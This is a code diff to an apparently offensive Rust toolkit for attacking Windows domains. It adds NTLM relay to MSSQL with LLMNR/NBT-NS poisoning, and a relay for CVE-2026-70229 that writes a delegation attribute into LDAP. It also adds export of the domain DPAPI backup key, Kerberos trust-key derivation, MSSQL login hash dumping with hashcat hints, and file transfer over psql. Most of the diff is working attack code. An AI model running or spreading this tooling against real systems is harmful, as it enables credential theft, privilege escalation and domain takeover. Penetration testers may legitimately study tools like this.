@@ -178,6 +178,11 @@ pub struct Cli {
     /// List compiled-in feature modules and exit
     #[arg(long)]
     modules: bool,
+
+    /// Accept invalid TLS certificates for core HTTP clients (ADCS/ESC8/SCCM/CES).
+    /// Verification is ON by default; use only against lab/private CAs.
+    #[arg(long, global = true, env = "OVERTHRONE_INSECURE_TLS")]
+    insecure_tls: bool,
 }
 
 #[derive(Clone, PartialEq, clap::ValueEnum)]
@@ -701,7 +706,7 @@ enum Commands {
         action: commands::adws::AdwsAction,
     },
 
-    /// NetExec-style multi-protocol host checker (smb/ldap/winrm/rpc)
+    /// NetExec-style multi-protocol host checker (smb/ldap/winrm/rpc/psql/mssql)
     #[command(alias = "netexec", alias = "cme")]
     Nxc {
         /// Protocol to check (`all` runs every protocol against each target)
@@ -713,6 +718,32 @@ enum Commands {
         /// Only print hosts that produced a result
         #[arg(long)]
         only_positive: bool,
+        /// Built-in module(s) to run (comma separated); use --list-modules
+        #[arg(long = "module", alias = "modules", value_delimiter = ',')]
+        modules: Vec<String>,
+        /// List built-in NXC modules and exit
+        #[arg(long = "list-modules")]
+        list_modules: bool,
+        /// Module option KEY=VALUE (repeatable), like NetExec -o KEY=VALUE
+        #[arg(
+            short = 'o',
+            long = "option",
+            alias = "options",
+            value_name = "KEY=VALUE"
+        )]
+        module_options: Vec<String>,
+        /// SQL query to run after psql/mssql authentication
+        #[arg(long)]
+        query: Option<String>,
+        /// Database for psql/mssql checks (default: postgres / master)
+        #[arg(long)]
+        database: Option<String>,
+        /// Download REMOTE to LOCAL after psql auth (2 values; repeatable)
+        #[arg(long = "get-file", value_names = ["REMOTE", "LOCAL"], num_args = 2)]
+        get_file: Vec<String>,
+        /// Upload LOCAL to REMOTE after psql auth (2 values; repeatable)
+        #[arg(long = "put-file", value_names = ["LOCAL", "REMOTE"], num_args = 2)]
+        put_file: Vec<String>,
     },
 
     /// MSSQL operations -- query execution, linked servers, xp_cmdshell, audit
@@ -1834,6 +1865,24 @@ enum MssqlAction {
         #[arg(long, default_value = "100")]
         max_rows: usize,
     },
+    /// Query the SQL server for the domain SID (NetExec mssql --get-sid)
+    GetSid {
+        /// Target SQL server
+        #[arg(short, long, required = true)]
+        target: String,
+    },
+    /// Enumerate database backups from msdb (NetExec mssql --list-backups)
+    ListBackups {
+        /// Target SQL server
+        #[arg(short, long, required = true)]
+        target: String,
+    },
+    /// Dump local SQL login password hashes from sys.sql_logins
+    LocalHashes {
+        /// Target SQL server
+        #[arg(short, long, required = true)]
+        target: String,
+    },
     /// Manage SQL Agent jobs -- list, start, stop
     AgentJob {
         /// Target SQL server
@@ -2668,6 +2717,25 @@ enum NtlmAction {
         #[arg(long)]
         socks5_proxy: Option<String>,
     },
+    /// NTLM relay to MSSQL with a built-in SQL query workflow
+    #[command(alias = "mssql-relay")]
+    MssqlRelay {
+        /// Target hosts for relay (mssql://host[:1433] or host[:port])
+        #[arg(short, long, required = true, value_delimiter = ',')]
+        targets: Vec<String>,
+        /// Listener port
+        #[arg(long, default_value = "0")]
+        port: u16,
+        /// SQL batch to execute on relayed sessions (default: SELECT @@VERSION)
+        #[arg(short, long, default_value = "SELECT @@VERSION")]
+        query: String,
+        /// Disable LLMNR/NBT-NS poisoning
+        #[arg(long)]
+        no_poison: bool,
+        /// SOCKS5 proxy address (host:port)
+        #[arg(long)]
+        socks5_proxy: Option<String>,
+    },
     /// NTLM relay via SMB protocol
     SmbRelay {
         /// Target hosts for relay
@@ -2814,6 +2882,38 @@ enum NtlmAction {
         /// SOCKS5 proxy for outbound connections
         #[arg(long)]
         socks5_proxy: Option<String>,
+    },
+    /// CVE-2026-70229: relay SMB NTLM auth into a signed LDAP session and
+    /// inject a ModifyRequest in the same signed/sealed SASL record.
+    #[command(alias = "ldap-reauth", alias = "ldap-signing-relay")]
+    Switcheroo {
+        /// LDAP target (ldap://host[:389] or ldaps://host[:636], or bare host)
+        #[arg(short, long, required = true)]
+        target: String,
+        /// Network interface to listen on
+        #[arg(short, long, default_value = "0.0.0.0")]
+        interface: String,
+        /// SMB listener port
+        #[arg(long, default_value = "445")]
+        port: u16,
+        /// DN of the LDAP object to modify
+        #[arg(long = "modify-dn")]
+        modify_dn: String,
+        /// Attribute to replace
+        #[arg(long, default_value = "msDS-AllowedToActOnBehalfOfOtherIdentity")]
+        attribute: String,
+        /// UTF-8 value to write
+        #[arg(long)]
+        value: String,
+        /// Hex-encoded binary value (overrides --value)
+        #[arg(long = "value-hex")]
+        value_hex: Option<String>,
+        /// Only relay this victim (DOMAIN\\user)
+        #[arg(long = "expected-victim")]
+        expected_victim: Option<String>,
+        /// Do not verify LDAPS server certificates
+        #[arg(long = "insecure-ldap-tls")]
+        insecure_ldap_tls: bool,
     },
     /// Standalone SMB daemon for credential capture or file serving
     #[command(alias = "smbd")]
@@ -3337,6 +3437,38 @@ enum SecretsAction {
         #[arg(long)]
         include_deleted: bool,
     },
+    /// Export the domain DPAPI backup key from a live DC via LSARPC
+    ///
+    /// Remote equivalent of `lsadump::backupkeys` / Impacket `dpapi.py backupkeys`.
+    /// Requires an elevated account on the target domain controller.
+    #[command(alias = "backupkey", alias = "dpapi-backupkeys")]
+    Backupkeys {
+        /// Domain controller hostname or IP
+        #[arg(short, long, required = true)]
+        target: String,
+        /// Directory to write <guid>.pvk and <guid>.der files
+        #[arg(long = "export-dir")]
+        export_dir: Option<String>,
+    },
+    /// Derive inter-realm Kerberos trust keys (lsadump::trust helper)
+    ///
+    /// Accepts a clear-text trust password or a raw LSA_AUTH_INFORMATION blob
+    /// and prints the AES256/AES128/RC4 keys for the inter-realm krbtgt account.
+    #[command(alias = "trust-keys")]
+    Trust {
+        /// Clear-text trust password
+        #[arg(long = "clear-password")]
+        clear_password: Option<String>,
+        /// Hex-encoded LSA_AUTH_INFORMATION blob or UTF-16LE clear password
+        #[arg(long = "auth-hex")]
+        auth_hex: Option<String>,
+        /// Source (trusting) domain DNS name
+        #[arg(long = "from-domain", required = true)]
+        from_domain: String,
+        /// Target (trusted) domain DNS name
+        #[arg(long = "to-domain", required = true)]
+        to_domain: String,
+    },
 }
 
 // ----------------------------------------------------------
@@ -3498,6 +3630,9 @@ async fn async_main() -> i32 {
     }
 
     let mut cli = Cli::parse();
+    if cli.insecure_tls {
+        overthrone_core::tls_policy::set_insecure_tls(true);
+    }
 
     // Load TOML config and merge into Cli.
     //
@@ -3774,9 +3909,9 @@ async fn async_main() -> i32 {
         #[cfg(feature = "reaper")]
         Commands::Assess { ref modules } => commands_impl::cmd_assess(&cli, modules).await,
         Commands::BloodHound { ref action } => commands_impl::cmd_bloodhound(&cli, action).await,
-        Commands::Secrets { ref action } => commands_impl::cmd_secrets(action).await,
+        Commands::Secrets { ref action } => commands_impl::cmd_secrets(&cli, action).await,
         #[cfg(feature = "relay")]
-        Commands::Ntlm { ref action } => cmd_ntlm(action.clone()).await,
+        Commands::Ntlm { ref action } => cmd_ntlm(&cli, action.clone()).await,
         #[cfg(feature = "forge")]
         Commands::Adcs { ref action } => commands_impl::cmd_adcs(&cli, action).await,
         Commands::Shell {
@@ -3814,7 +3949,32 @@ async fn async_main() -> i32 {
             protocol,
             ref targets,
             only_positive,
-        } => commands::nxc::cmd_nxc(&cli, protocol, targets.clone(), only_positive).await,
+            ref modules,
+            list_modules,
+            ref module_options,
+            ref query,
+            ref database,
+            ref get_file,
+            ref put_file,
+        } => {
+            let extras = commands::nxc::NxcExtras {
+                module_options: module_options.clone(),
+                query: query.clone(),
+                database: database.clone(),
+                get_file: get_file.clone(),
+                put_file: put_file.clone(),
+            };
+            commands::nxc::cmd_nxc(
+                &cli,
+                protocol,
+                targets.clone(),
+                only_positive,
+                modules.clone(),
+                list_modules,
+                extras,
+            )
+            .await
+        }
         Commands::Mssql {
             ref action,
             ref proxy,
@@ -4844,7 +5004,11 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
             println!(
                 " {} Mode: {}",
                 ">".bright_black(),
-                if *exploit { "EXPLOIT" } else { "assessment (dry-run)" }
+                if *exploit {
+                    "EXPLOIT"
+                } else {
+                    "assessment (dry-run)"
+                }
             );
             let config = overthrone_hunter::attacks::SmsaHijackConfig {
                 dc_ip: dc_ip.clone(),
@@ -4902,7 +5066,9 @@ async fn cmd_exploit(cli: &Cli, action: ExploitAction) -> i32 {
                 }
             }
             if result.vulnerable {
-                banner::print_warn("Target may be exposed to CVE-2026-70229 (patch-level dependent)");
+                banner::print_warn(
+                    "Target may be exposed to CVE-2026-70229 (patch-level dependent)",
+                );
             } else {
                 banner::print_info("Target not exposed or LDAP 389/TCP closed");
             }
@@ -5252,7 +5418,7 @@ fn parse_relay_targets(targets: &[String]) -> Vec<overthrone_relay::RelayTarget>
 
 // cmd_ntlm
 #[cfg(feature = "relay")]
-async fn cmd_ntlm(action: NtlmAction) -> i32 {
+async fn cmd_ntlm(cli: &Cli, action: NtlmAction) -> i32 {
     use overthrone_relay::{Protocol, RelayController, RelayControllerConfig, RelayTarget};
     use std::net::SocketAddr;
 
@@ -5381,27 +5547,11 @@ async fn cmd_ntlm(action: NtlmAction) -> i32 {
                 }
             };
 
-            let relay_targets: Vec<RelayTarget> = targets
-                .iter()
-                .filter_map(|t| {
-                    let parts: Vec<&str> = t.split(':').collect();
-                    let ip = parts[0].to_string();
-                    let port = parts.get(1).and_then(|p| p.parse().ok()).unwrap_or(445);
-                    let addr: SocketAddr = format!("{}:{}", ip, port).parse().ok()?;
-                    let protocol = if port == 80 {
-                        Protocol::Http
-                    } else if port == 443 {
-                        Protocol::Https
-                    } else {
-                        Protocol::Smb
-                    };
-                    Some(RelayTarget {
-                        address: addr,
-                        protocol,
-                        username: None,
-                    })
-                })
-                .collect();
+            let relay_targets: Vec<RelayTarget> = parse_relay_targets(&targets);
+            if relay_targets.is_empty() {
+                banner::print_fail("No valid relay targets specified");
+                return 1;
+            }
 
             let armed_command = command.clone();
             let config = RelayControllerConfig {
@@ -5897,6 +6047,192 @@ async fn cmd_ntlm(action: NtlmAction) -> i32 {
                 }
             }
         }
+        NtlmAction::MssqlRelay {
+            targets,
+            port: _,
+            query,
+            no_poison,
+            socks5_proxy,
+        } => {
+            let relay_targets = parse_relay_targets(&targets);
+            if relay_targets.is_empty() {
+                banner::print_fail("No valid MSSQL relay targets (use mssql://host[:1433])");
+                return 1;
+            }
+            println!(
+                "{} Starting MSSQL relay to {} target(s); SQL batch: {}",
+                "".bright_black(),
+                relay_targets.len(),
+                query.cyan()
+            );
+            let config = RelayControllerConfig {
+                interface: "0.0.0.0".to_string(),
+                llmnr: true,
+                nbtns: true,
+                mdns: false,
+                mitm6: false,
+                responder: true,
+                relay_targets,
+                challenge: None,
+                wpad_script: None,
+                downgrade_auth: false,
+                no_poison,
+                ldap_signing_bypass: false,
+                tls_config: None,
+                auto_coerce_targets: Vec::new(),
+                auto_coerce_listener: None,
+                socks5_proxy,
+                http_relay_config: None,
+                auto_coerce_parallel: false,
+                auto_coerce_mode: "all".to_string(),
+                auto_coerce_max_retries: 1,
+                auto_coerce_credentials: None,
+                tls_relay_config: None,
+                analyze_only: false,
+                poison_ip: None,
+                wpad_config: None,
+                post_auth_command: Some(query),
+            };
+            let mut controller = RelayController::new(config);
+            match controller.initialize().await {
+                Ok(_) => match controller.start().await {
+                    Ok(_) => {
+                        banner::print_success(
+                            "MSSQL relay started -- SQL batch armed on successful sessions",
+                        );
+                        0
+                    }
+                    Err(e) => {
+                        banner::print_fail(&format!("MSSQL relay failed: {}", e));
+                        1
+                    }
+                },
+                Err(e) => {
+                    banner::print_fail(&format!("Controller init failed: {}", e));
+                    1
+                }
+            }
+        }
+        NtlmAction::Switcheroo {
+            target,
+            interface,
+            port,
+            modify_dn,
+            attribute,
+            value,
+            value_hex,
+            expected_victim,
+            insecure_ldap_tls,
+        } => {
+            use overthrone_relay::ldap_reauth::LdapReauthConfig;
+            use overthrone_relay::{SmbDaemon, SmbDaemonConfig, SmbDaemonMode};
+
+            let creds = match require_creds(cli) {
+                Ok(c) => c,
+                Err(e) => return e,
+            };
+            let spec = if target.contains("://") {
+                target.clone()
+            } else {
+                format!("ldap://{target}")
+            };
+            let parsed = parse_relay_targets(&[spec]);
+            let Some(relay_target) = parsed.into_iter().next() else {
+                banner::print_fail(&format!("Invalid LDAP target: {target}"));
+                return 1;
+            };
+            if !matches!(relay_target.protocol, Protocol::Ldap | Protocol::Ldaps) {
+                banner::print_fail("Switcheroo only relays to ldap:// or ldaps:// targets");
+                return 1;
+            }
+            let value_bytes = match value_hex.as_deref() {
+                Some(h) => match hex::decode(h.trim().trim_start_matches("0x")) {
+                    Ok(v) => v,
+                    Err(e) => {
+                        banner::print_fail(&format!("Invalid --value-hex: {e}"));
+                        return 1;
+                    }
+                },
+                None => value.into_bytes(),
+            };
+            let nt_hash = match creds.nthash() {
+                Some(h) => match hex::decode(h.trim().trim_start_matches("0x")) {
+                    Ok(v) => Some(v),
+                    Err(e) => {
+                        banner::print_fail(&format!("Invalid NT hash: {e}"));
+                        return 1;
+                    }
+                },
+                None => None,
+            };
+            let password = creds.password().map(str::to_string);
+            if nt_hash.is_none() && password.is_none() {
+                banner::print_fail(
+                    "Switcheroo needs a password or NT hash (Kerberos tickets are not supported)",
+                );
+                return 1;
+            }
+            let domain = if creds.domain.is_empty() {
+                "CORP".to_string()
+            } else {
+                creds.domain.clone()
+            };
+            let mut reauth = LdapReauthConfig::new(
+                relay_target.clone(),
+                domain,
+                creds.username.clone(),
+                password.clone().unwrap_or_default(),
+                modify_dn.clone(),
+                attribute.clone(),
+                value_bytes,
+            );
+            reauth.password = password;
+            reauth.nt_hash = nt_hash;
+            reauth.expected_victim = expected_victim;
+            reauth.verify_tls = !insecure_ldap_tls;
+
+            println!(
+                "{} CVE-2026-70229 Switcheroo relay: SMB :{} -> signed LDAP {} (attribute {}, dn {})",
+                "".bright_black(),
+                port,
+                relay_target.address.to_string().cyan(),
+                attribute.cyan(),
+                modify_dn.cyan()
+            );
+            let config = SmbDaemonConfig {
+                listen_ip: interface,
+                listen_port: port,
+                challenge: None,
+                mode: SmbDaemonMode::Capture,
+                domain_name: "LAN".to_string(),
+                socks5_proxy: None,
+                capture_kerberos: false,
+                krb_relay_target: None,
+                ldap_reauth: Some(reauth),
+            };
+            let mut daemon = SmbDaemon::new(config);
+            match daemon.start().await {
+                Ok(_) => {
+                    banner::print_success(
+                        "Switcheroo relay listening -- coerced/authenticated SMB clients trigger the same-record ModifyRequest",
+                    );
+                    if tokio::signal::ctrl_c().await.is_err() {
+                        banner::print_fail("Failed to register Ctrl+C handler");
+                    }
+                    daemon.stop();
+                    println!(
+                        "{} Captured {} credential(s)",
+                        "".bright_black(),
+                        daemon.get_captured_credentials().len()
+                    );
+                    0
+                }
+                Err(e) => {
+                    banner::print_fail(&format!("Switcheroo relay failed: {}", e));
+                    1
+                }
+            }
+        }
         NtlmAction::SmbDaemon {
             interface,
             port,
@@ -5941,14 +6277,19 @@ async fn cmd_ntlm(action: NtlmAction) -> i32 {
                         Some(t) => t,
                         None => {
                             banner::print_fail(&format!(
-                                "--krb-relay: cannot parse '{}' (use ldap://host / ldaps://host / http://host / https://host)",
+                                "--krb-relay: cannot parse '{}' (use ldap://host / ldaps://host / http://host / https://host / smb://host)",
                                 spec
                             ));
                             return 1;
                         }
                     };
                     match target.protocol {
-                        Protocol::Ldap | Protocol::Ldaps | Protocol::Http | Protocol::Https => {
+                        Protocol::Ldap
+                        | Protocol::Ldaps
+                        | Protocol::Http
+                        | Protocol::Https
+                        | Protocol::Webdav
+                        | Protocol::Smb => {
                             banner::print_success(&format!(
                                 "Kerberos relay armed -> {} (captured AP-REQs authenticate as the victim)",
                                 target.address
@@ -5957,7 +6298,7 @@ async fn cmd_ntlm(action: NtlmAction) -> i32 {
                         }
                         other => {
                             banner::print_fail(&format!(
-                                "--krb-relay: protocol {other} not supported for AP-REQ forwarding; use ldap:// ldaps:// http:// https://"
+                                "--krb-relay: protocol {other} not supported for AP-REQ forwarding; use ldap:// ldaps:// http:// https:// webdav:// smb://"
                             ));
                             return 1;
                         }
@@ -6018,6 +6359,7 @@ async fn cmd_ntlm(action: NtlmAction) -> i32 {
                 socks5_proxy: None,
                 capture_kerberos: krb5_capture,
                 krb_relay_target: krb_relay_target.clone(),
+                ldap_reauth: None,
             };
             if share_root.is_some() {
                 banner::print_success(&format!(
@@ -10564,7 +10906,7 @@ async fn cmd_spray(
 
 // cmd_mssql
 async fn cmd_mssql(cli: &Cli, action: MssqlAction, proxy: Option<&str>) -> i32 {
-    use overthrone_core::mssql::{MssqlClient, MssqlConfig};
+    use overthrone_core::mssql::{MssqlClient, MssqlConfig, mssql_hash_kind, mssql_hashcat_mode};
 
     banner::print_module_banner("MSSQL");
     let creds = match require_creds(cli) {
@@ -11075,6 +11417,132 @@ async fn cmd_mssql(cli: &Cli, action: MssqlAction, proxy: Option<&str>) -> i32 {
                 banner::print_info("No matches");
             } else {
                 banner::print_success(&format!("{} match(es)", total));
+            }
+            let _ = client.close().await;
+        }
+        MssqlAction::GetSid { target } => {
+            let config = if use_hash {
+                MssqlConfig::new(&target)
+                    .with_ntlm_hash_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            } else {
+                MssqlConfig::new(&target)
+                    .with_ntlm_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            };
+            let mut client = match MssqlClient::connect(config).await {
+                Ok(c) => c,
+                Err(e) => {
+                    banner::print_fail(&format!("Connect failed: {}", e));
+                    return 1;
+                }
+            };
+            match client.get_domain_sid().await {
+                Ok(sid) => banner::print_success(&format!("Domain SID {}", sid)),
+                Err(e) => {
+                    banner::print_fail(&format!("Failed to query domain SID: {}", e));
+                    let _ = client.close().await;
+                    return 1;
+                }
+            }
+            let _ = client.close().await;
+        }
+        MssqlAction::ListBackups { target } => {
+            let config = if use_hash {
+                MssqlConfig::new(&target)
+                    .with_ntlm_hash_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            } else {
+                MssqlConfig::new(&target)
+                    .with_ntlm_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            };
+            let mut client = match MssqlClient::connect(config).await {
+                Ok(c) => c,
+                Err(e) => {
+                    banner::print_fail(&format!("Connect failed: {}", e));
+                    return 1;
+                }
+            };
+            match client.list_backups().await {
+                Ok(result) if result.rows.is_empty() => banner::print_info("No backups returned"),
+                Ok(result) => {
+                    let header = format!(
+                        "{:<20} {:<15} {}",
+                        "Backup Name", "Encryption", "Backup Path"
+                    );
+                    println!("{}", header.bold());
+                    println!("{}", "-".repeat(header.len()));
+                    for row in &result.rows {
+                        let name = row.first().and_then(|v| v.as_deref()).unwrap_or("-").trim();
+                        let encrypted = row.get(3).and_then(|v| v.as_deref()).unwrap_or("-").trim();
+                        let path = row.get(2).and_then(|v| v.as_deref()).unwrap_or("-").trim();
+                        println!("{:<20} {:<15} {}", name.cyan(), encrypted.yellow(), path);
+                    }
+                    banner::print_success(&format!("{} backup(s) found", result.rows.len()));
+                }
+                Err(e) => {
+                    banner::print_fail(&format!("Backup enumeration failed: {}", e));
+                    let _ = client.close().await;
+                    return 1;
+                }
+            }
+            let _ = client.close().await;
+        }
+        MssqlAction::LocalHashes { target } => {
+            let config = if use_hash {
+                MssqlConfig::new(&target)
+                    .with_ntlm_hash_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            } else {
+                MssqlConfig::new(&target)
+                    .with_ntlm_auth(&creds.domain, &creds.username, &secret)
+                    .with_database("master")
+                    .with_proxy(proxy)
+            };
+            let mut client = match MssqlClient::connect(config).await {
+                Ok(c) => c,
+                Err(e) => {
+                    banner::print_fail(&format!("Connect failed: {}", e));
+                    return 1;
+                }
+            };
+            match client.list_local_logins().await {
+                Ok(result) if result.rows.is_empty() => {
+                    banner::print_info("No SQL logins returned")
+                }
+                Ok(result) => {
+                    let header = format!("{:<16} {:<10} {}", "Login Name", "Hash type", "Hash");
+                    println!("{}", header.bold());
+                    println!("{}", "-".repeat(header.len()));
+                    for row in &result.rows {
+                        let name = row.first().and_then(|v| v.as_deref()).unwrap_or("-");
+                        let hash = row.get(2).and_then(|v| v.as_deref()).unwrap_or("");
+                        if hash.eq_ignore_ascii_case("NULL") || hash.is_empty() {
+                            continue;
+                        }
+                        let kind = row
+                            .get(1)
+                            .and_then(|v| v.as_deref())
+                            .map(str::to_string)
+                            .unwrap_or_else(|| mssql_hash_kind(hash).to_string());
+                        let mode = mssql_hashcat_mode(hash)
+                            .map(|m| format!("  (hashcat -m {})", m))
+                            .unwrap_or_default();
+                        println!("{:<16} {:<10} {}{}", name.cyan(), kind.yellow(), hash, mode);
+                    }
+                    banner::print_success(&format!("{} SQL login(s) found", result.rows.len()));
+                }
+                Err(e) => {
+                    banner::print_fail(&format!("Local hash dump failed: {}", e));
+                    let _ = client.close().await;
+                    return 1;
+                }
             }
             let _ = client.close().await;
         }
